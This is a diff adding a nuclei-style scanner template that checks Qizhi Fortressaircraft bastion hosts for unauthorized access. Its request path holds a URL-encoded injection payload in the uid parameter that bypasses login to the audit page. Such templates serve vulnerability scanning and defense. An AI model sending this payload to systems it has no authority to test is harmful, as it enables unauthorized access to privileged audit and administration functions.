@@ -1,0 +1,31 @@
+id: qizhi-fortressaircraft-unauth
+name: Qizhi Fortressaircraft Unauthorized Access
+author: ritikchaddha
+severity: high
+description: Qizhi Fortressaircraft is vulnerable to Unauthorized Access.
+tags:
+- qizhi
+- fortressaircraft
+- unauth
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/FjMRJfCqmXfwPzGYq5Vhkw
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /audit/gui_detail_view.php?token=1&id=%5C&uid=%2Cchr(97))%20or%201:%20print%20chr(121)%2bchr(101)%2bchr(115)%0d%0a%23&login=shterm
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - 错误的id
+    - 审计管理员
+    - 事件审计
+  - type: status
+    status:
+    - 200
